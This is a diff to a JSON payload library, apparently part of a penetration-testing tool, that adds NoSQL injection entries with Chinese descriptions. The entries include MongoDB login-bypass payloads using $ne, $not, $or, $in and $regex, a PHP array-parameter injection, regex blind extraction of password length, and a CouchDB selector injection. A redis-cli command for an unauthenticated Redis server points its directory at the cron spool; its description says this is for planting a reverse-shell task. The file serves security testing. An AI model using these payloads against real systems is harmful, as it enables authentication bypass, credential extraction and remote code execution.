@@ -146,6 +146,158 @@
       "vars": [],
       "risk": "low",
       "source": "OWASP NoSQL Injection"
+    },
+    {
+      "id": "nosql-mongo-not",
+      "title": "MongoDB $not 取反",
+      "category": "MongoDB 认证绕过",
+      "code": "{\"username\":\"admin\",\"password\":{\"$not\":{\"$eq\":\"wrong\"}}}",
+      "desc": "用 $not 对等值条件取反，当目标把 $ne、$gt 列入黑名单时仍可让密码校验恒真。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "nosql-mongo-in",
+      "title": "MongoDB $in 枚举账号",
+      "category": "操作符注入",
+      "code": "{\"username\":{\"$in\":[\"admin\",\"root\"]},\"password\":{\"$ne\":\"\"}}",
+      "desc": "用 $in 一次匹配多个候选用户名，适合不知道确切账号时批量尝试。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "operator"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-mongo-type",
+      "title": "MongoDB $type 探测字段类型",
+      "category": "操作符注入",
+      "code": "{\"username\":{\"$type\":\"string\"},\"password\":{\"$type\":\"string\"}}",
+      "desc": "先确认字段是字符串类型，再决定用正则还是比较操作符，避免注入类型不匹配报错。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "type"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-mongo-regex-user",
+      "title": "用户名正则匹配",
+      "category": "MongoDB 认证绕过",
+      "code": "{\"username\":{\"$regex\":\"^adm\"},\"password\":{\"$ne\":\"\"}}",
+      "desc": "把正则放在用户名字段并配合 $ne 空串，适合已知用户名前缀的登录框。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "regex"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-mongo-where-bool",
+      "title": "where 布尔表达式",
+      "category": "操作符注入",
+      "code": "{\"$where\":\"this.password.length > 0\"}",
+      "desc": "用服务端 JavaScript 执行布尔表达式，注意 $where 在多数生产配置中已被禁用。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "where"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-php-array",
+      "title": "PHP 数组参数形态",
+      "category": "操作符注入",
+      "code": "username[$ne]=admin&password[$ne]=admin",
+      "desc": "PHP 会把 a[$ne]=x 解析成数组，后端直接丢给 MongoDB 时变成操作符，这是最常见的成因。",
+      "tags": [
+        "nosql",
+        "php",
+        "array"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP"
+    },
+    {
+      "id": "nosql-mongo-regex-length",
+      "title": "正则长度盲注",
+      "category": "盲注与时间",
+      "code": "{\"username\":\"admin\",\"password\":{\"$regex\":\"^.{5}$\"}}",
+      "desc": "用 .{n} 推断密码长度，再逐位替换字符做前缀匹配，靠响应差异完成盲注。",
+      "tags": [
+        "nosql",
+        "blind",
+        "regex"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-mongo-or-bypass",
+      "title": "双分支 $or 组合",
+      "category": "操作符注入",
+      "code": "{\"$or\":[{\"username\":\"admin\"},{\"username\":{\"$ne\":\"\"}}],\"password\":{\"$ne\":\"\"}}",
+      "desc": "外层 $or 保证至少一个分支成立，适合单个操作符被过滤时的组合绕过。",
+      "tags": [
+        "nosql",
+        "mongodb",
+        "or"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-redis-cron",
+      "title": "Redis 未授权写计划任务",
+      "category": "其他 NoSQL",
+      "code": "redis-cli -h {{target}} -p 6379 config set dir /var/spool/cron/",
+      "desc": "未授权 Redis 修改持久化目录指向 cron 目录，再写入反弹任务；仅限授权测试。",
+      "tags": [
+        "nosql",
+        "redis",
+        "rce"
+      ],
+      "vars": [
+        "target"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "nosql-couch-selector",
+      "title": "CouchDB selector 注入",
+      "category": "其他 NoSQL",
+      "code": "{\"selector\":{\"password\":{\"$ne\":\"\"}}}",
+      "desc": "CouchDB 的 _find 接口接受 selector，条件对象可被注入为匹配任意文档。",
+      "tags": [
+        "nosql",
+        "couchdb",
+        "selector"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
     }
   ]
 }
